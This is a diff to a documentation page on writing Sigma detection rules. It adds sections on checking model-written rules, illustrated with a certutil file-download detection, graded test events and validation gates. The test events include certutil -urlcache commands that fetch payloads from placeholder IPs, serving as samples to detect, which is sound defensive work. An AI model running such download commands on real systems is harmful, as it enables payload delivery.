@@ -4,7 +4,7 @@ title: Writing detections
 description: Turn a behaviour into conditions that match the values your logs record, pick fields an attacker can't control, and catch rules that match nothing or far too much.
 ---
 
-A detection is a set of assumptions about field values. Each value, modifier and condition assumes something about how the log writes the event, and a wrong assumption converts without an error. The sections below cover modifiers, bit masks, field choice, and two vetting exercises with a rule that matches nothing and a rule that matches far too much. [Anatomy of a detection](/docs/anatomy) covers selections, lists and conditions.
+A detection is a set of assumptions about field values. Each value, modifier and condition assumes something about how the log writes the event, and a wrong assumption converts without an error. The sections below cover modifiers, bit masks, field choice, two vetting exercises with a rule that matches nothing and a rule that matches far too much, and the checks a model-written draft needs. [Sigma and native queries](/docs/sigma) covers selections, lists and conditions.
 
 ## Matching values
 
@@ -269,6 +269,88 @@ level: high
 
 The events in these exercises run against the Sigma rule. [Testing detections](/docs/testing) keeps them next to the rule, and [Testing and deployment](/docs/detection-as-code/deployment#run-it-in-the-siem) runs the converted query in the real engine.
 
+## Model-written rules
+
+Models write SPL and KQL in seconds, and Microsoft's own documentation asks you to [review the generated query](https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-security-copilot-query-assistant) before acting on it. That review is far easier on a short Sigma rule than on 891 characters of generated query. Models also mix schemas, and the draft below shows the usual result, with sensible tags and level and a field name that exists nowhere.
+
+```sigma live exercise targets="kusto@microsoft_xdr,splunk,esql" focus="9-12"
+title: Certutil downloads a file
+tags:
+  - attack.command-and-control
+  - attack.t1105
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: '\certutil.exe'
+    CommandLineArguments|contains|all:
+      - 'urlcache'
+      - 'http'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker uses certutil to download a payload to the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -split -f http://203.0.113.7/payload.exe C:\\Users\\Public\\p.exe"},
+  {"_expect": true, "_note": "An attacker downloads with certutil from PowerShell, writing URLCache in capitals", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "certutil -URLCache -f https://198.51.100.20/update.dat update.dat"},
+  {"_expect": false, "_note": "A user inspects a downloaded certificate with certutil -dump", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\explorer.exe", "CommandLine": "certutil -dump C:\\Users\\jsmith\\Downloads\\contoso.cer"}
+]
+```
+
+Defender XDR refuses to convert, because the `microsoft_xdr` pipeline checks every field against `DeviceProcessEvents`. Splunk and ES|QL convert without complaint, though, into queries that would run on schedule and return nothing. Before reading on, try to fix the field name in the editor.
+
+## Catching it before deployment
+
+You fix it with `CommandLine`, which is the [taxonomy](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-appendix-taxonomy.md) name for the command line in process creation events.
+
+```sigma live targets="kusto@microsoft_xdr,splunk,esql" focus="9-12"
+title: Certutil downloads a file
+tags:
+  - attack.command-and-control
+  - attack.t1105
+logsource:
+  product: windows
+  category: process_creation
+detection:
+  selection:
+    Image|endswith: '\certutil.exe'
+    CommandLine|contains|all:
+      - 'urlcache'
+      - 'http'
+  condition: selection
+level: high
+```
+```json events
+[
+  {"_expect": true, "_note": "An attacker uses certutil to download a payload to the Public folder", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "CommandLine": "certutil.exe -urlcache -split -f http://203.0.113.7/payload.exe C:\\Users\\Public\\p.exe"},
+  {"_expect": true, "_note": "An attacker downloads with certutil from PowerShell, writing URLCache in capitals", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "certutil -URLCache -f https://198.51.100.20/update.dat update.dat"},
+  {"_expect": false, "_note": "A user inspects a downloaded certificate with certutil -dump", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\explorer.exe", "CommandLine": "certutil -dump C:\\Users\\jsmith\\Downloads\\contoso.cer"}
+]
+```
+
+Your strict pipeline only catches names that exist nowhere, which leaves you open to a harder mistake. A model fluent in Defender KQL may write `ProcessCommandLine`, which is a real column, and `microsoft_xdr` passes it through as `ProcessCommandLine contains "urlcache"`. On Splunk the same name becomes a field Sysmon data doesn't have. Only the test events, written in the Sigma schema, fail on every target, so each gate below catches something the others miss.
+
+| Gate | Catches |
+| --- | --- |
+| `sigma check` | Invented ATT&CK tags such as `attack.t1218.099` |
+| A pipeline that [fails on unmapped fields](/docs/schemas#failing-on-unknown-fields) | Field names that exist nowhere, for one SIEM |
+| Graded test events | Real field names from the wrong schema, on every SIEM |
+
+> [!WARNING] A clean conversion is not a working rule
+> Most backends turn any field name into a query. Treat "it converted" as a syntax check only.
+
+## Grounding the model
+
+When you ask a model for a rule, you should give it the threat report, the closest [SigmaHQ rules](https://github.com/SigmaHQ/sigma) and the log source's field list, and ask for a rule with `falsepositives`, `level` and graded events. The research points the same way. [SigmaGen](https://ctid.mitre.org/events/apac-2025/07%20-%20SigmaGen.pdf) and [SIGMERGE](https://www.usenix.org/conference/usenixsecurity26/presentation/cai) both start from known good rules, because general models get the syntax and the ATT&CK mappings wrong when left to themselves.
+
+> [!FIELD] Microsoft, 2026
+> Microsoft's [CTI-REALM benchmark](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/) scores agents that read a threat report and write Sigma and KQL against emulated attacks. Removing the tools that ground the agent in real schemas and data made every model worse.
+
+Conversion is the other half of the argument. A backend gives the same query for the same rule, pipeline and version, so you test it once. A model translating SPL to KQL may answer differently each day. Once the draft exists, run `sigma check`, convert with a strict pipeline, test against the rule's events and a sample of real data, and review the Sigma diff in a pull request like any other change. [Testing and deployment](/docs/detection-as-code/deployment) has the workflow.
+
+That repeatability only holds while your versions stay put. pySigma-backend-elasticsearch 2.2.1 converts `CommandLine|contains: 'urlcache'` to ``CommandLine like "*urlcache*"``, and 2.3.0 converts the same rule to ``to_lower(`CommandLine`) like "*urlcache*"``, so one minor release rewrote every ES|QL query in your repository. You should pin each backend version in `requirements.txt` and commit the generated queries, as an upgrade then shows up as one reviewable diff instead of a change in alert volume.
+
 ## References
 
 - [Sigma modifiers](https://sigmahq.io/docs/basics/modifiers.html)
@@ -282,3 +364,8 @@ The events in these exercises run against the Sigma rule. [Testing detections](/
 - [Microsoft: Think before you ClickFix](https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique/)
 - [Azure-Sentinel: ClickFix and FileFix execution correlated with RunMRU](https://github.com/Azure/Azure-Sentinel/blob/master/Hunting%20Queries/Microsoft%20365%20Defender/Execution/ClickFixRunDialogAndFileFixExecution.yaml)
 - [SigmaHQ: Potential ClickFix Execution Pattern - Registry](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/registry/registry_set/registry_set_potential_clickfix_execution.yml)
+- [Sigma taxonomy appendix](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-appendix-taxonomy.md)
+- [Microsoft: Security Copilot query assistant in advanced hunting](https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-security-copilot-query-assistant)
+- [Cai et al., From Texts to Rules (USENIX Security 2026)](https://www.usenix.org/conference/usenixsecurity26/presentation/cai)
+- [MITRE CTID: SigmaGen (APAC workshop, 2025)](https://ctid.mitre.org/events/apac-2025/07%20-%20SigmaGen.pdf)
+- [SigmaHQ: pySigma-backend-elasticsearch v2.3.0 release notes](https://github.com/SigmaHQ/pySigma-backend-elasticsearch/releases/tag/v2.3.0)
